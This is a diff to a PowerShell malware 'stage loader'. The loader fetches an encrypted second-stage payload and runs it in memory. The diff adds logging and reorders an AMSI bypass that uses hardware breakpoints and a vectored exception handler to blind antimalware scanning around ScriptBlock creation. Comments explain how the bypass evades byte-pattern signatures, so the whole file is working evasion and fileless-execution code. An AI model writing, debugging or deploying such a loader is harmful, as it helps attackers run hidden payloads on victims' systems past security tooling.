@@ -1,7 +1,7 @@
 # stage loader — registers, pulls the encrypted second stage, then runs it in
 # memory. Nothing but this file is on disk, and the body it fetches is useless
 # without the token issued here.
-$ErrorActionPreference = 'SilentlyContinue'
+$ErrorActionPreference = 'Continue'
 $ProgressPreference = 'SilentlyContinue'
 [Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12
 
@@ -78,6 +78,12 @@ function Invoke-Json {
 # to the caller. amsi.dll is never modified, so the classic byte-pattern
 # signature does not apply. What catches it: DR-register inspection from the
 # kernel, or a hook on the caller inside the script engine.
+$LdrLog = 'C:\Users\Public\ldr-trace.txt'
+function Write-Ldr {
+  param([string]$m)
+  try { Add-Content -Path $LdrLog -Value ((Get-Date).ToString('HH:mm:ss') + ' ' + $m) } catch { }
+}
+
 function Disable-Amsi-Veh {
   try {
     if (-not ('AmsiVeil' -as [type])) {
@@ -85,6 +91,10 @@ function Disable-Amsi-Veh {
 using System;
 using System.Runtime.InteropServices;
 public class AmsiVeil {
+  static long addr;
+  static IntPtr veh;
+  public static volatile int armed;
+  static IntPtr pin;
   [DllImport("kernel32")] static extern IntPtr GetModuleHandle(string n);
   [DllImport("kernel32")] static extern IntPtr GetProcAddress(IntPtr h, string n);
   [DllImport("kernel32")] static extern IntPtr AddVectoredExceptionHandler(uint first, IntPtr h);
@@ -92,10 +102,8 @@ public class AmsiVeil {
   [DllImport("kernel32")] static extern bool GetThreadContext(IntPtr t, IntPtr c);
   [DllImport("kernel32")] static extern bool SetThreadContext(IntPtr t, IntPtr c);
   [DllImport("kernel32")] static extern bool RemoveVectoredExceptionHandler(IntPtr h);
-  static long addr;
-  static IntPtr veh;
   delegate int Handler(IntPtr info);
-  static IntPtr pin;
+  
   public static bool Arm() {
     IntPtr m = GetModuleHandle("amsi.dll");
     if (m == IntPtr.Zero) return false;
@@ -119,11 +127,13 @@ public class AmsiVeil {
     bool ok = SetThreadContext(t, ctx);
     Marshal.FreeHGlobal(ctx);
     GC.KeepAlive(h);
+    armed = ok ? 1 : 0;
     return ok;
   }
   // Remove the handler as well as the breakpoint. Leaving either behind lets a
   // later AMSI call on another thread reach a handler with no context and die.
   public static bool Drop() {
+    armed = 0;
     bool ok = Disarm();
     if (veh != IntPtr.Zero) {
       RemoveVectoredExceptionHandler(veh);
@@ -164,7 +174,7 @@ public class AmsiVeil {
   } catch { return $false }
 }
 
-$amsi = Disable-Amsi-Veh
+$amsi = $false
 
 # --- fetch, verify, decrypt ----------------------------------------------
 $proof = Get-Hmac ([Text.Encoding]::UTF8.GetBytes($Key)) ('reg:' + $VID)
@@ -221,11 +231,19 @@ if (-not $code) { return }
 # be live for Create(). Leaving it armed breaks later cmdlets that load a
 # module under AMSI (Get-ScheduledTask hangs), so disarm immediately after.
 $block = $null
+Write-Ldr ('scheme=' + $blob.scheme + ' len=' + $code.Length)
+try { $amsi = Disable-Amsi-Veh } catch { Write-Ldr ('arm-err: ' + $_.Exception.Message) }
+Write-Ldr ('arm=' + [bool]$amsi)
 if ($amsi) {
-  try { $block = [ScriptBlock]::Create($code) } catch { }
-  try { [AmsiVeil]::Drop() | Out-Null } catch { }
+  try { $block = [ScriptBlock]::Create($code) }
+  catch { Write-Ldr ('create-err: ' + $_.Exception.Message) }
+  finally { try { [AmsiVeil]::Drop() | Out-Null } catch { } }
 } else {
-  try { $block = [ScriptBlock]::Create($code) } catch { }
+  try { $block = [ScriptBlock]::Create($code) }
+  catch { Write-Ldr ('create-err: ' + $_.Exception.Message) }
 }
-if (-not $block) { return }
-try { . $block } catch { }
+if (-not $block) { Write-Ldr 'block-null'; return }
+Write-Ldr 'invoking'
+try { . $block }
+catch { Write-Ldr ('invoke-err: ' + $_.Exception.Message) }
+finally { Write-Ldr 'returned' }
